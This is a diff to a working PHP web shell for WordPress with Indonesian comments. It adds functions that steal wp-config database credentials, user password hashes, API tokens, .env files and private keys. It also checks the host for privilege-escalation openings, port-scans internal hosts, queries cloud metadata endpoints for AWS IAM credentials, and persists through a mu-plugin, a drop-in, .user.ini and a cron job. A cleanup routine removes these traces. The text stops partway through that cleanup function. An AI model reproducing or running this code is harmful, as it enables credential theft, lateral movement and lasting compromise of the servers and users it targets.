@@ -64,7 +64,13 @@ function shell_code($key = null) {
  *   wpcli&c=<args>                         jalankan WP-CLI (wp di PATH / wp-cli.phar di docroot)
  *   cmd&c=<command>[&cwd=<dir>]            exec (dipakai panel)
  *   php&c=<base64>                         eval PHP (output ditangkap)
- *   persist[&f=<path>]                     copy shell ini ke path (default mu-plugin)
+ *   persist[&m=mu,dropin,ini,cron][&f=<path>]  persist: salin shell ke mu-plugin + drop-in advanced-cache.php / .user.ini / cron
+ *                                              (file asing gak ditimpa; f = path mu-plugin custom)
+ *   harvest                                kumpulin wp-config creds, wp_users hash, option sensitif, .env, .git/config, key, backup
+ *   privesc                                checklist naik hak: sudo, SUID/SGID, getcap, cron writable, docker.sock, shadow, env
+ *   pivot[&h=host1,host2][&p=port1,port2][&meta=0][&to=ms]  portscan loopback/SERVER_ADDR/gateway + banner + metadata cloud + container
+ *   cleanup&confirm=1[&x=file1,file2]      hapus persist, restore wp-config, user bbhx/wp_svc, komentar bbhx, file ekstra
+ *   wipe&confirm=1[&x=file1,file2]         cleanup + hapus file shell ini
  *   selfdestruct&confirm=1                 hapus file ini
  * Selain nama aksi di atas = command shell biasa (GET/POST, opsional &cwd=).
  * Exec engine: shell_exec -> exec -> system -> passthru -> popen -> proc_open -> pcntl_exec -> FFI -> COM -> LD_PRELOAD (mail).
@@ -655,8 +661,11 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
         if ($cfg !== '') {
             $w['wp_config'] = $cfg;
             $src = (string) @file_get_contents($cfg);
-            foreach (['DB_NAME', 'DB_USER', 'DB_PASSWORD', 'DB_HOST'] as $k) {
-                if (preg_match('/define\s*\(\s*[\'"]' . $k . '[\'"]\s*,\s*[\'"]([^\'"]*)[\'"]\s*\)/i', $src, $m)) $w[strtolower($k)] = $m[1];
+            foreach (['DB_NAME' => 'db_name', 'DB_USER' => 'db_user', 'DB_PASSWORD' => 'db_pass', 'DB_HOST' => 'db_host'] as $k => $f) {
+                if (preg_match('/define\s*\(\s*[\'"]' . $k . '[\'"]\s*,\s*[\'"]([^\'"]*)[\'"]\s*\)/i', $src, $m)) {
+                    $w[$f] = $m[1];
+                    $w[strtolower($k)] = $m[1];
+                }
             }
             if (preg_match('/\$table_prefix\s*=\s*[\'"]([^\'"]+)[\'"]/', $src, $m)) $w['table_prefix'] = $m[1];
         }
@@ -777,6 +786,502 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
             return @rmdir($p);
         }
         return false;
+    }
+
+    /** env yang kelihatan sensitif (PASS/SECRET/TOKEN/KEY/AWS/API/DB_/MYSQL...) buat harvest/pivot/privesc. */
+    function bbhx_s_env_secrets($max = 60) {
+        $all = @getenv();
+        if (!is_array($all)) $all = [];
+        foreach ([$_SERVER, $_ENV] as $src) {
+            if (!is_array($src)) continue;
+            foreach ($src as $k => $v) { if (!isset($all[$k]) && (is_string($v) || is_int($v) || is_float($v))) $all[$k] = (string) $v; }
+        }
+        $out = [];
+        foreach ($all as $k => $v) {
+            $k = (string) $k; $v = (string) $v;
+            if ($v === '' || strlen($v) > 4096) continue;
+            if (preg_match('/(PASS|PWD|SECRET|TOKEN|API_?KEY|ACCESS_KEY|PRIVATE_KEY|CREDENTIAL|AUTH|DB_|MYSQL|AWS_|WEBHOOK)/i', $k)) {
+                $out[$k] = strlen($v) > 300 ? substr($v, 0, 300) . '...' : $v;
+                if (count($out) >= $max) break;
+            }
+        }
+        return $out;
+    }
+    /** folder akar buat scan file harvest: document_root, cwd, folder shell; duplikat/nested di-skip. */
+    function bbhx_s_scan_bases() {
+        $cand = [];
+        $dr = rtrim(str_replace('\\', '/', (string) ($_SERVER['DOCUMENT_ROOT'] ?? '')), '/');
+        $hasDoc = ($dr !== '' && @is_dir($dr));
+        if ($hasDoc) $cand[] = $dr;
+        $cw = str_replace('\\', '/', (string) @getcwd());
+        if ($cw !== '' && @is_dir($cw)) $cand[] = $cw;
+        $sd = str_replace('\\', '/', dirname(BBHX_SELF));
+        if ($sd !== '' && @is_dir($sd)) $cand[] = $sd;
+        $out = []; $seen = [];
+        usort($cand, function ($a, $b) { return strlen($a) <=> strlen($b); });
+        foreach ($cand as $d) {
+            $r = @realpath($d);
+            $k = strtolower(str_replace('\\', '/', $r !== false ? $r : $d));
+            $dup = false;
+            foreach ($seen as $sr) { if ($k === $sr || strpos($k, $sr . '/') === 0) { $dup = true; break; } }
+            if (!$dup) { $seen[] = $k; $out[] = $d; }
+        }
+        return $out;
+    }
+    /** HARVEST: wp-config + DB (user hash, option sensitif) + .env/.git/config/key/backup/log + env var. */
+    function bbhx_s_harvest() {
+        $res = ['ok' => true, 'ts' => date('c')];
+        $cfgPath = bbhx_s_wpconfig_path();
+        $cfg = ['found' => false, 'path' => $cfgPath, 'writable' => false, 'table_prefix' => '', 'defines' => [], 'secrets' => []];
+        if ($cfgPath !== '') {
+            $src = (string) @file_get_contents($cfgPath);
+            $defs = [];
+            if (preg_match_all('/define\s*\(\s*([\'"])([A-Za-z0-9_]+)\1\s*,\s*([\'"])((?:\\\\.|(?!\3).)*)\3\s*\)/i', $src, $m, PREG_SET_ORDER)) {
+                foreach ($m as $x) $defs[$x[2]] = stripslashes($x[4]);
+            }
+            $prefix = '';
+            if (preg_match('/\$table_prefix\s*=\s*[\'"]([^\'"]+)[\'"]/', $src, $m2)) $prefix = $m2[1];
+            $sec = [];
+            foreach ($defs as $k => $v) {
+                if ($v === '') continue;
+                if (preg_match('/PASS|SECRET|KEY|SALT|TOKEN|AUTH|_USER$/i', (string) $k)) $sec[$k] = $v;
+            }
+            $cfg = ['found' => true, 'path' => $cfgPath, 'writable' => @is_writable($cfgPath), 'table_prefix' => $prefix, 'defines' => $defs, 'secrets' => $sec];
+        }
+        $res['wp_config'] = $cfg;
+        $prefix = (string) ($cfg['table_prefix'] ?? '');
+        if ($prefix === '') $prefix = 'wp_';
+        $pt = '`' . str_replace('`', '``', $prefix);
+        $db = ['ok' => false, 'users' => [], 'options' => [], 'spam_comments' => 0];
+        list($m, $err) = bbhx_s_db();
+        if (!$m) {
+            $db['error'] = (string) $err;
+        } else {
+            $db['ok'] = true;
+            $q = @$m->query("SELECT ID, user_login, user_pass, user_email, user_registered FROM {$pt}users` ORDER BY ID ASC LIMIT 500");
+            if ($q) {
+                while ($r = $q->fetch_assoc()) {
+                    $h = (string) $r['user_pass'];
+                    $ht = (strpos($h, '$wp$') === 0) ? 'wp' : ((strpos($h, '$P$') === 0 || strpos($h, '$H$') === 0) ? 'phpass' : 'other');
+                    $db['users'][] = ['id' => (int) $r['ID'], 'login' => (string) $r['user_login'], 'hash' => $h, 'hash_type' => $ht, 'email' => (string) $r['user_email'], 'registered' => (string) $r['user_registered']];
+                }
+                $q->free();
+            }
+            $oq = @$m->query("SELECT option_name, option_value FROM {$pt}options` WHERE option_name REGEXP 'pass|secret|token|api_?key|license|_key|aws|smtp|webhook|private' LIMIT 120");
+            if ($oq) {
+                while ($r = $oq->fetch_assoc()) {
+                    $v = (string) $r['option_value'];
+                    $db['options'][] = ['name' => (string) $r['option_name'], 'value' => strlen($v) > 400 ? substr($v, 0, 400) . '...' : $v, 'bytes' => strlen($v)];
+                }
+                $oq->free();
+            }
+            $cq = @$m->query("SELECT COUNT(*) FROM {$pt}comments` WHERE comment_author LIKE 'bbhx%'");
+            if ($cq) { $rr = $cq->fetch_row(); $db['spam_comments'] = (int) ($rr[0] ?? 0); $cq->free(); }
+            $m->close();
+        }
+        $res['db'] = $db;
+        $envs = []; $git = []; $keys = []; $backups = []; $logs = [];
+        $maxFiles = 3000; $seen = 0;
+        $reEnv = '/^(\.env(?:\..+)?|env\.php|secrets?\.(?:json|ya?ml|txt))$/i';
+        $reKey = '/(\.pem|\.key|\.ppk|id_rsa|id_dsa|id_ecdsa|id_ed25519)$/i';
+        $reBak = '/(\.sql(\.gz)?|\.bak|\.old|\.orig|~|\.dump|\.zip|\.tar(\.gz)?|\.tgz|\.7z|\.rar|wp-config\.php\.[a-z0-9]+)$/i';
+        $reLog = '/^(debug\.log|error_log|access\.log|error\.log|php_errorlog)$/i';
+        $walk = function ($dir, $depth) use (&$walk, &$envs, &$keys, &$backups, &$logs, &$seen, $maxFiles, $reEnv, $reKey, $reBak, $reLog) {
+            if ($depth > 4 || $seen >= $maxFiles) return;
+            $items = @scandir($dir);
+            if (!is_array($items)) return;
+            foreach ($items as $e) {
+                if ($e === '.' || $e === '..' || $e === '.git' || $e === 'node_modules' || $e === 'wp-includes' || $e === 'wp-admin') continue;
+                $p = rtrim($dir, '/\\') . DIRECTORY_SEPARATOR . $e;
+                if (++$seen > $maxFiles) return;
+                if (@is_dir($p) && !@is_link($p)) { $walk($p, $depth + 1); continue; }
+                if (!@is_file($p)) continue;
+                $bn = (string) $e; $sz = (int) @filesize($p);
+                if (preg_match($reEnv, $bn)) {
+                    $raw = (string) @file_get_contents($p, false, null, 0, 65536);
+                    $vars = [];
+                    foreach (preg_split('/\r\n|\r|\n/', $raw) as $line) {
+                        $line = trim($line);
+                        if ($line === '' || $line[0] === '#') continue;
+                        if (preg_match('/^(?:export\s+)?([A-Za-z_][A-Za-z0-9_.-]*)\s*=\s*(.*)$/', $line, $mm)) {
+                            $v = trim($mm[2]);
+                            if (strlen($v) >= 2 && (($v[0] === '"' && substr($v, -1) === '"') || ($v[0] === "'" && substr($v, -1) === "'"))) $v = substr($v, 1, -1);
+                            $vars[$mm[1]] = strlen($v) > 300 ? substr($v, 0, 300) . '...' : $v;
+                        }
+                    }
+                    if ($vars) $envs[] = ['path' => $p, 'bytes' => $sz, 'vars' => $vars];
+                } elseif (preg_match($reKey, $bn) || preg_match('/-----BEGIN [A-Z ]*PRIVATE KEY-----/', (string) @file_get_contents($p, false, null, 0, 200))) {
+                    $head = (string) @file_get_contents($p, false, null, 0, 160);
+                    $first = trim((string) strtok($head, "\n"));
+                    $keys[] = ['path' => $p, 'bytes' => $sz, 'preview' => substr($first, 0, 80), 'private' => (strpos($head, 'PRIVATE KEY') !== false)];
+                } elseif (preg_match($reBak, $bn)) {
+                    $backups[] = ['path' => $p, 'bytes' => $sz];
+                } elseif (preg_match($reLog, $bn)) {
+                    $logs[] = ['path' => $p, 'bytes' => $sz];
+                }
+            }
+        };
+        $bases = bbhx_s_scan_bases();
+        foreach ($bases as $b) $walk($b, 0);
+        foreach ($bases as $b) {
+            $gc = rtrim($b, '/\\') . '/.git/config';
+            if (!@is_file($gc)) continue;
+            $raw = (string) @file_get_contents($gc, false, null, 0, 65536);
+            $urls = [];
+            if (preg_match_all('/^\s*url\s*=\s*(.+)$/mi', $raw, $mm)) {
+                foreach ($mm[1] as $u) {
+                    $u = trim($u);
+                    if (preg_match('#^[a-z0-9+.-]+://[^/@:\s]+:[^/@\s]+@#i', $u)) $u = preg_replace('#(://[^/@:\s]+):[^/@\s]*@#', '$1:***@', $u);
+                    $urls[] = $u;
+                }
+            }
+            $git[] = ['path' => $gc, 'remotes' => array_values(array_unique($urls)), 'has_credentials' => (bool) preg_match('/^\s*url\s*=\s*[a-z0-9+.-]+:\/\/[^\/@\s]+:[^\/@\s]+@/mi', $raw)];
+        }
+        $res['env'] = $envs;
+        $res['git'] = $git;
+        $res['keys'] = $keys;
+        $res['backups'] = array_slice($backups, 0, 80);
+        $res['backups_truncated'] = count($backups) > 80;
+        $res['logs'] = array_slice($logs, 0, 40);
+        $res['env_vars'] = bbhx_s_env_secrets();
+        return $res;
+    }
+    /** PRIVESC: checklist cepat naik hak (sudo, SUID/SGID, caps, cron, docker, shadow, file writable, env). */
+    function bbhx_s_privesc() {
+        $win = stripos(PHP_OS, 'WIN') === 0;
+        $r = ['ok' => true, 'os' => PHP_OS, 'uname' => @php_uname(), 'user' => '', 'uid' => null, 'gid' => null,
+            'root' => false, 'potentials' => [], 'sudo' => '', 'suid' => [], 'caps' => [], 'cron_writable' => [],
+            'docker_sock' => null, 'shadow_readable' => false, 'wp_config' => null, 'env_secrets' => []];
+        if (function_exists('posix_geteuid') && function_exists('posix_getpwuid')) {
+            $u = @posix_getpwuid(@posix_geteuid());
+            if (is_array($u)) { $r['user'] = (string) $u['name']; $r['uid'] = (int) $u['uid']; }
+            if (function_exists('posix_getegid')) $r['gid'] = @posix_getegid();
+        }
+        if ($r['user'] === '') $r['user'] = (string) @get_current_user();
+        if ($win) { $w = trim(bbhx_s_exec('whoami')); if ($w !== '' && strpos($w, '[bbhx]') !== 0) $r['user'] = $w; }
+        $r['id'] = trim(bbhx_s_exec($win ? 'whoami /groups' : 'id'));
+        $r['root'] = ($r['uid'] === 0) || strtolower((string) $r['user']) === 'root' || (bool) preg_match('/\b(cn=root|uid=0)\b/', (string) $r['id']);
+        if ($r['root']) $r['potentials'][] = 'sudah root/administrator';
+        $r['env_secrets'] = bbhx_s_env_secrets();
+        $cfg = bbhx_s_wpconfig_path();
+        if ($cfg !== '') {
+            $w = @is_writable($cfg);
+            $r['wp_config'] = ['path' => $cfg, 'writable' => $w];
+            if ($w) $r['potentials'][] = 'wp-config.php writable (bisa edit define / inject)';
+        }
+        foreach (['/var/run/docker.sock', '/run/docker.sock', '/run/podman/podman.sock'] as $sock) {
+            if (@file_exists($sock)) {
+                $r['docker_sock'] = ['path' => $sock, 'writable' => @is_writable($sock)];
+                if ($r['docker_sock']['writable']) $r['potentials'][] = 'docker socket writable: ' . $sock;
+                break;
+            }
+        }
+        if (@is_readable('/etc/shadow')) { $r['shadow_readable'] = true; $r['potentials'][] = '/etc/shadow readable'; }
+        if (!$win) {
+            $sudoBin = trim(bbhx_s_exec('command -v sudo'));
+            if ($sudoBin !== '' && $sudoBin[0] === '/' && $r['uid'] !== null && $r['uid'] !== 0) {
+                $o = trim(bbhx_s_exec('sudo -n -l 2>&1'));
+                $r['sudo'] = $o;
+                if (preg_match('/NOPASSWD|\(ALL(?::ALL)?\)\s+ALL/i', $o) && stripos($o, 'password is required') === false && stripos($o, 'not allowed') === false) $r['potentials'][] = 'sudo NOPASSWD terdeteksi (cek output sudo)';
+            }
+            $o = trim(bbhx_s_exec('timeout 10 find / -xdev \( -perm -4000 -o -perm -2000 \) -type f 2>/dev/null'));
+            $lines = [];
+            foreach (preg_split('/\r\n|\r|\n/', $o) as $ln) { $ln = trim($ln); if ($ln !== '' && $ln[0] === '/') $lines[] = $ln; }
+            $r['suid'] = array_slice($lines, 0, 200);
+            foreach (array_slice($lines, 0, 60) as $s) {
+                if (preg_match('#/(nmap|find|vim|vi|less|more|bash|sh|dash|zsh|python[0-9.]*|perl|ruby|php[0-9.]*|awk|env|tar|zip|cp|mv|pkexec|su|mount|chsh|chfn|newgrp|gdb|nano|journalctl|systemctl|docker|kubectl)$#', $s)) $r['potentials'][] = 'SUID/SGID menarik: ' . $s;
+            }
+            $gcBin = trim(bbhx_s_exec('command -v getcap'));
+            if ($gcBin !== '' && $gcBin[0] === '/') {
+                $o2 = trim(bbhx_s_exec('timeout 8 getcap -r / 2>/dev/null'));
+                $cl = [];
+                foreach (preg_split('/\r\n|\r|\n/', $o2) as $ln) { $ln = trim($ln); if ($ln !== '' && strpos($ln, '=') !== false) $cl[] = $ln; }
+                $r['caps'] = array_slice($cl, 0, 100);
+                foreach (array_slice($cl, 0, 40) as $c) {
+                    if (preg_match('/cap_(setuid|setgid|dac_read_search|sys_admin|sys_ptrace|net_raw|sys_module)/', $c)) $r['potentials'][] = 'capability menarik: ' . $c;
+                }
+            }
+            foreach (['/etc/crontab', '/etc/cron.d', '/etc/cron.daily', '/etc/cron.hourly', '/etc/cron.weekly', '/etc/cron.monthly', '/var/spool/cron', '/var/spool/cron/crontabs'] as $cp) {
+                if (@file_exists($cp) && @is_writable($cp)) $r['cron_writable'][] = $cp;
+            }
+            if ($r['cron_writable']) $r['potentials'][] = 'cron writable: ' . implode(', ', $r['cron_writable']);
+            foreach (['/etc/passwd', '/etc/shadow', '/etc/sudoers', '/root/.ssh/authorized_keys'] as $wf) {
+                if (@file_exists($wf) && @is_writable($wf)) $r['potentials'][] = $wf . ' writable';
+            }
+        }
+        $cw = (string) @getcwd();
+        if ($cw !== '' && @is_writable($cw)) $r['potentials'][] = 'cwd writable: ' . $cw;
+        $r['potentials'] = array_values(array_unique($r['potentials']));
+        return $r;
+    }
+    /** HTTP GET sederhana via stream (timeout pendek) buat metadata cloud. */
+    function bbhx_s_http_get($url, $headers = [], $timeout = 0.8) {
+        if (!function_exists('file_get_contents')) return [0, ''];
+        $opts = ['method' => 'GET', 'timeout' => (float) $timeout, 'ignore_errors' => true, 'follow_location' => 0];
+        if ($headers) $opts['header'] = implode("\r\n", $headers) . "\r\n";
+        $ctx = @stream_context_create(['http' => $opts]);
+        $http_response_header = [];
+        $body = @file_get_contents($url, false, $ctx);
+        $code = 0;
+        if (is_array($http_response_header) && !empty($http_response_header[0]) && preg_match('/\s(\d{3})\b/', (string) $http_response_header[0], $m)) $code = (int) $m[1];
+        return [$code, $body === false ? '' : (string) $body];
+    }
+    /** Cek metadata cloud (AWS IMDSv1/v2, GCP, Azure, DO, Alibaba, OpenStack) — timeout pendek per endpoint. */
+    function bbhx_s_metadata($timeout = 0.8) {
+        $out = [];
+        $checks = [
+            ['aws', 'http://169.254.169.254/latest/meta-data/', []],
+            ['digitalocean', 'http://169.254.169.254/metadata/v1/', []],
+            ['azure', 'http://169.254.169.254/metadata/instance?api-version=2021-02-01', ['Metadata: true']],
+            ['openstack', 'http://169.254.169.254/openstack/latest/meta_data.json', []],
+            ['gcp', 'http://metadata.google.internal/computeMetadata/v1/?recursive=true', ['Metadata-Flavor: Google']],
+            ['alibaba', 'http://100.100.100.200/latest/meta-data/', []],
+        ];
+        foreach ($checks as $c) {
+            list($code, $body) = bbhx_s_http_get($c[1], $c[2], $timeout);
+            if ($code > 0 && $body !== '' && stripos($body, 'Not Found') === false && stripos($body, '<html') === false) {
+                $out[] = ['name' => $c[0], 'url' => $c[1], 'code' => $code, 'body' => strlen($body) > 1200 ? substr($body, 0, 1200) . '...' : $body];
+            }
+        }
+        $tokCtx = @stream_context_create(['http' => ['method' => 'PUT', 'timeout' => (float) $timeout, 'ignore_errors' => true, 'header' => "X-aws-ec2-metadata-token-ttl-seconds: 60\r\n"]]);
+        $tok = @file_get_contents('http://169.254.169.254/latest/api/token', false, $tokCtx);
+        if (is_string($tok) && trim($tok) !== '') {
+            $h = ['X-aws-ec2-metadata-token: ' . trim($tok)];
+            list($c1, $role) = bbhx_s_http_get('http://169.254.169.254/latest/meta-data/iam/security-credentials/', $h, $timeout);
+            if ($c1 === 200 && trim($role) !== '') {
+                $role = trim(strtok($role, "\n"));
+                list($c2, $cred) = bbhx_s_http_get('http://169.254.169.254/latest/meta-data/iam/security-credentials/' . rawurlencode($role), $h, $timeout);
+                if ($c2 === 200 && $cred !== '') $out[] = ['name' => 'aws-imdsv2', 'url' => 'iam/security-credentials/' . $role, 'code' => 200, 'body' => substr($cred, 0, 1200)];
+            }
+        }
+        return $out;
+    }
+    /** PIVOT: scan port loopback + SERVER_ADDR + gateway (+h host manual) + banner grab + metadata cloud + env + container. */
+    function bbhx_s_pivot($hosts = '', $ports = '', $timeout = 0.3, $doMeta = true) {
+        $t0 = microtime(true);
+        $targets = [];
+        $add = function ($h) use (&$targets) {
+            $h = trim((string) $h);
+            if ($h !== '' && filter_var($h, FILTER_VALIDATE_IP) && !in_array($h, $targets, true)) $targets[] = $h;
+        };
+        $add('127.0.0.1');
+        $add((string) ($_SERVER['SERVER_ADDR'] ?? ''));
+        $hn = (string) @gethostname();
+        if ($hn !== '') { $ip = @gethostbyname($hn); if ($ip !== $hn) $add($ip); }
+        $rt = @file_get_contents('/proc/net/route');
+        if (is_string($rt) && $rt !== '') {
+            foreach (preg_split('/\r\n|\r|\n/', $rt) as $i => $line) {
+                if ($i === 0 || trim($line) === '') continue;
+                $f = preg_split('/\s+/', trim($line));
+                if (is_array($f) && count($f) >= 4 && $f[1] === '00000000') $add(long2ip((int) hexdec($f[2])));
+            }
+        }
+        foreach (array_filter(array_map('trim', explode(',', (string) $hosts))) as $h) {
+            if (filter_var($h, FILTER_VALIDATE_IP)) $add($h);
+            elseif (preg_match('/^[a-z0-9.-]+$/i', $h)) { $ip = @gethostbyname($h); if ($ip !== $h) $add($ip); }
+        }
+        $defPorts = [21, 22, 23, 25, 53, 80, 110, 111, 135, 139, 143, 443, 445, 993, 995, 1433, 1521, 2049, 2375, 2376, 3000, 3306, 3389, 5432, 5672, 6379, 8080, 8081, 8443, 9000, 9090, 9200, 11211, 27017];
+        $pl = [];
+        foreach (array_filter(array_map('trim', explode(',', (string) $ports))) as $p) {
+            if (preg_match('/^\d{1,5}$/', $p) && (int) $p >= 1 && (int) $p <= 65535) $pl[] = (int) $p;
+        }
+        if (!$pl) $pl = $defPorts;
+        $pl = array_slice(array_values(array_unique($pl)), 0, 80);
+        $targets = array_slice($targets, 0, 4);
+        $timeout = max(0.05, min(3.0, (float) $timeout));
+        $open = [];
+        $httpPorts = [80, 443, 3000, 8000, 8008, 8080, 8081, 8088, 8090, 8443, 8888, 9000, 9090, 9200];
+        foreach ($targets as $th) {
+            foreach ($pl as $p) {
+                $errno = 0; $errstr = '';
+                $fp = @fsockopen($th, $p, $errno, $errstr, $timeout);
+                if (!$fp) continue;
+                @stream_set_timeout($fp, 1);
+                if (in_array($p, $httpPorts, true)) {
+                    @fwrite($fp, "HEAD / HTTP/1.0\r\nHost: " . $th . "\r\nConnection: close\r\n\r\n");
+                    $b = @fread($fp, 800);
+                } else {
+                    $b = @fread($fp, 300);
+                }
+                @fclose($fp);
+                $banner = '';
+                if (is_string($b) && $b !== '') {
+                    $banner = trim(preg_replace('/[\x00-\x08\x0b-\x1f\x7f]+/', ' ', $b));
+                    if (strlen($banner) > 220) $banner = substr($banner, 0, 220);
+                }
+                $open[] = ['host' => $th, 'port' => $p, 'banner' => $banner];
+            }
+        }
+        $c1 = @file_get_contents('/proc/1/cgroup');
+        $res = [
+            'ok' => true, 'targets' => $targets, 'ports' => $pl, 'open' => $open,
+            'env_secrets' => bbhx_s_env_secrets(),
+            'container' => ['proc1_cgroup' => is_string($c1) ? trim(substr($c1, 0, 600)) : '', 'dockerenv' => @file_exists('/.dockerenv')],
+            'metadata' => $doMeta ? bbhx_s_metadata() : [],
+        ];
+        $res['elapsed_ms'] = (int) round((microtime(true) - $t0) * 1000);
+        return $res;
+    }
+    /** PERSIST: mu-plugin (+drop-in advanced-cache.php / .user.ini / cron, gak pernah nimpa file asing). */
+    function bbhx_s_persist_full($modes, $f = '') {
+        $modes = array_values(array_unique(array_filter(array_map('trim', explode(',', strtolower((string) $modes))))));
+        if (!$modes) $modes = ['mu'];
+        $selfData = @file_get_contents(BBHX_SELF);
+        if ($selfData === false) return ['ok' => false, 'error' => 'gagal baca shell sendiri: ' . BBHX_SELF];
+        $base = defined('ABSPATH') ? rtrim(ABSPATH, '/\\') : rtrim((string) ($_SERVER['DOCUMENT_ROOT'] ?? ''), '/\\');
+        if ($base === '') $base = dirname(BBHX_SELF);
+        $muPath = $base . '/wp-content/mu-plugins/bbhx-persist.php';
+        if ($f !== '') $muPath = bbhx_s_abs($f);
+        $installed = [];
+        if (in_array('mu', $modes, true) || $f !== '') {
+            $dir = dirname($muPath);
+            if (!@is_dir($dir)) @mkdir($dir, 0755, true);
+            $ok = @file_put_contents($muPath, $selfData) !== false;
+            $installed[] = ['mode' => 'mu', 'ok' => $ok, 'path' => $muPath, 'url' => bbhx_s_url($muPath), 'bytes' => strlen($selfData)];
+        }
+        $wpContent = rtrim($base, '/\\') . '/wp-content';
+        if (in_array('dropin', $modes, true) && @is_dir($wpContent)) {
+            $dp = $wpContent . '/advanced-cache.php';
+            $loader = '<' . "?php\n// bbhx-persist drop-in (aman dihapus)\n@include_once __DIR__ . '/mu-plugins/bbhx-persist.php';\n";
+            if (!@file_exists($dp)) {
+                $ok = @file_put_contents($dp, $loader) !== false;
+                $installed[] = ['mode' => 'dropin', 'ok' => $ok, 'path' => $dp, 'note' => 'dibuat (dimuat WP kalau WP_CACHE=true)'];
+            } elseif ((string) @file_get_contents($dp) === $loader) {
+                $installed[] = ['mode' => 'dropin', 'ok' => true, 'path' => $dp, 'note' => 'sudah ada (punya bbhx)'];
+            } else {
+                $installed[] = ['mode' => 'dropin', 'ok' => true, 'skipped' => true, 'path' => $dp, 'note' => 'advanced-cache.php asing sudah ada — TIDAK ditimpa'];
+            }
+        }
+        if (in_array('ini', $modes, true)) {
+            $ini = rtrim($base, '/\\') . '/.user.ini';
+            $iniData = "; bbhx-persist\n; auto_prepend_file untuk PHP-FPM/CGI (hapus file ini buat melepas)\nauto_prepend_file=" . $muPath . "\n";
+            if (!@file_exists($ini)) {
+                $ok = @file_put_contents($ini, $iniData) !== false;
+                $installed[] = ['mode' => 'user.ini', 'ok' => $ok, 'path' => $ini, 'note' => 'dibuat (aktif di PHP-FPM/CGI)'];
+            } elseif (strpos((string) @file_get_contents($ini), 'bbhx-persist') !== false) {
+                $installed[] = ['mode' => 'user.ini', 'ok' => true, 'path' => $ini, 'note' => 'sudah ada (punya bbhx)'];
+            } else {
+                $installed[] = ['mode' => 'user.ini', 'ok' => true, 'skipped' => true, 'path' => $ini, 'note' => '.user.ini asing sudah ada — TIDAK ditimpa'];
+            }
+        }
+        if (in_array('cron', $modes, true) && stripos(PHP_OS, 'WIN') !== 0) {
+            $cb = trim(bbhx_s_exec('command -v crontab'));
+            $host = (string) ($_SERVER['HTTP_HOST'] ?? '');
+            if ($cb === '' || $cb[0] !== '/') {
+                $installed[] = ['mode' => 'cron', 'ok' => true, 'skipped' => true, 'note' => 'crontab tidak tersedia'];
+            } elseif ($host === '') {
+                $installed[] = ['mode' => 'cron', 'ok' => true, 'skipped' => true, 'note' => 'HTTP_HOST kosong (dipanggil dari CLI?)'];
+            } else {
+                $https = (!empty($_SERVER['HTTPS']) && $_SERVER['HTTPS'] !== 'off') || (int) ($_SERVER['SERVER_PORT'] ?? 80) === 443;
+                $url = ($https ? 'https' : 'http') . '://' . $host . bbhx_s_url(BBHX_SELF) . '?bbhx=' . rawurlencode('echo BBHX_CRON');
+                $cur = (string) bbhx_s_exec('crontab -l 2>/dev/null');
+                if (strpos($cur, 'BBHX_CRON') !== false) {
+                    $installed[] = ['mode' => 'cron', 'ok' => true, 'note' => 'entry cron BBHX_CRON sudah ada', 'url' => $url];
+                } else {
+                    $line = '* * * * * curl -s ' . escapeshellarg($url) . ' >/dev/null 2>&1';
+                    $cmd = '(crontab -l 2>/dev/null; echo ' . escapeshellarg($line) . ') | crontab - 2>&1';
+                    $o = trim((string) bbhx_s_exec($cmd));
+                    $now = (string) bbhx_s_exec('crontab -l 2>/dev/null');
+                    $ok = (strpos($now, 'BBHX_CRON') !== false);
+                    $installed[] = ['mode' => 'cron', 'ok' => $ok, 'note' => $ok ? 'entry cron ditambah (tiap menit)' : ('gagal pasang cron' . ($o !== '' ? ': ' . substr($o, 0, 120) : '')), 'url' => $url];
+                }
+            }
+        }
+        $first = $installed[0] ?? ['path' => '', 'url' => '', 'bytes' => 0, 'ok' => false];
+        $anyOk = false;
+        foreach ($installed as $it) if (!empty($it['ok']) && empty($it['skipped'])) $anyOk = true;
+        return ['ok' => $anyOk, 'path' => $first['path'] ?? '', 'url' => $first['url'] ?? '', 'bytes' => $first['bytes'] ?? 0, 'installed' => $installed];
+    }
+    /** CLEANUP/WIPE: hapus persist, restore wp-config, hapus user/komentar bbhx*, file ekstra, (wipe) shell sendiri. */
+    function bbhx_s_cleanup($wipe = false, $extra = '') {
+        $items = [];
+        $add = function ($what, $ok, $detail = '', $skipped = false) use (&$items) {
+            $items[] = ['what' => $what, 'ok' => (bool) $ok, 'skipped' => (bool) $skipped, 'detail' => (string) $detail];
+        };
+        $base = defined('ABSPATH') ? rtrim(ABSPATH, '/\\') : rtrim((string) ($_SERVER['DOCUMENT_ROOT'] ?? ''), '/\\');
+        if ($base === '') $base = dirname(BBHX_SELF);
+        $dp = rtrim($base, '/\\') . '/wp-content/advanced-cache.php';
+        if (@is_file($dp)) {
+            if (strpos((string) @file_get_contents($dp), 'bbhx-persist') !== false) $add('dropin', @unlink($dp), $dp);
+        }
+        $inis = [rtrim($base, '/\\') . '/.user.ini', dirname(BBHX_SELF) . '/.user.ini'];
+        foreach (array_unique($inis) as $ini) {
+            if (@is_file($ini) && strpos((string) @file_get_contents($ini), 'bbhx-persist') !== false) $add('user.ini', @unlink($ini), $ini);
+        }
+        $mu = rtrim($base, '/\\') . '/wp-content/mu-plugins/bbhx-persist.php';
+        if (@is_file($mu)) $add('mu-plugin', @unlink($mu), $mu);
+        if (stripos(PHP_OS, 'WIN') !== 0) {
+            $cb = trim(bbhx_s_exec('command -v crontab'));
+            if ($cb !== '' && $cb[0] === '/') {
+                $cur = (string) bbhx_s_exec('crontab -l 2>/dev/null');
+                $all = 0; $keep = [];
+                foreach (preg_split('/\r\n|\r|\n/', $cur) as $line) {
+                    if ($line === '') continue;
+                    $all++;
+                    if (strpos($line, 'bbhx=') !== false && strpos($line, 'BBHX_CRON') !== false) continue;
+                    if (strpos($line, 'bbhx-persist') !== false) continue;
+                    $keep[] = $line;
+                }
+                if ($all !== count($keep)) {
+                    $tmp = rtrim(sys_get_temp_dir(), '/\\') . '/bbhx_cron_' . bin2hex(random_bytes(4));
+                    if (@file_put_contents($tmp, $keep ? implode("\n", $keep) . "\n" : '') !== false) {
+                        bbhx_s_exec('crontab ' . escapeshellarg($tmp) . ' 2>&1');
+                        @unlink($tmp);
+                        $add('cron', true, ($all - count($keep)) . ' entry cron bbhx dihapus');
+                    } else $add('cron', false, 'gagal tulis temp cron');
+                }
+            }
+        }
+        $cfg = bbhx_s_wpconfig_path();
